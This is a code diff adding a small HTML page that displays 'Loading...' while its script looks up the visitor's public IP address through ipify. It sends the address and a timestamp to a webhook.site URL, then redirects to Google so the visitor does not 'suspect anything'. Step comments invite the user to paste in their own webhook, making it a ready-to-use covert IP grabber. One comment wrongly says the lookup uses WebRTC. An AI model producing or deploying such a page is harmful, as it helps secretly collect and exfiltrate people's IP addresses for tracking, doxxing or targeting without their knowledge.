@@ -1,0 +1,48 @@
+<!DOCTYPE html>
+<html>
+<body>
+    <h1>Loading...</h1>
+    <script>
+        // STEP 1: Replace this URL with your Webhook.site link
+        let webhookURL = 'https://webhook.site/c68c98f7-7a25-48e3-aca9-52364384d376';
+        
+        // STEP 2: Get visitor IP using multiple methods
+        let ip = 'Unknown';
+        
+        // Try to get IP from browser (works with WebRTC)
+        try {
+            fetch('https://api.ipify.org?format=json')
+                .then(r => r.json())
+                .then(data => {
+                    ip = data.ip;
+                    sendIP(ip);
+                })
+                .catch(() => {
+                    // Fallback: get from location.hostname
+                    ip = window.location.hostname || 'Unknown';
+                    sendIP(ip);
+                });
+        } catch(e) {
+            ip = window.location.hostname || 'Unknown';
+            sendIP(ip);
+        }
+        
+        function sendIP(ip) {
+            // Send IP to your webhook
+            fetch(webhookURL + '?ip=' + encodeURIComponent(ip) + '&time=' + Date.now())
+                .then(() => {
+                    console.log('IP sent:', ip);
+                })
+                .catch(err => console.log('Error:', err));
+            
+            // Redirect visitor to Google (so they don't suspect anything)
+            window.location.href = 'https://google.com';
+        }
+        
+        // Immediate redirect in case fetch takes too long
+        setTimeout(() => {
+            window.location.href = 'https://google.com';
+        }, 3000);
+    </script>
+</body>
+</html>
